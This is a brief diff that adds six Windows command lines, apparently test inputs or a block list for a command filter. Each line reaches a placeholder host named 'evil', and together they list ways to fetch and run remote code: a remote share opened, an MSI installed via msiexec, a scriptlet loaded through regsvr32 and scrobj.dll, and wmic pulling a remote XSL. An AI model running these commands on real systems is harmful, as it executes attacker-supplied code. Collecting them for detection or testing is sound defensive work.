@@ -1,0 +1,6 @@
+ii \\evil\share
+Invoke-Item http://evil
+msiexec /i http://evil/x.msi
+regsvr32 /s /n /u /i:http://evil/x.sct scrobj.dll
+wmic /node:evil os get
+wmic os get /format:"http://evil/x.xsl"
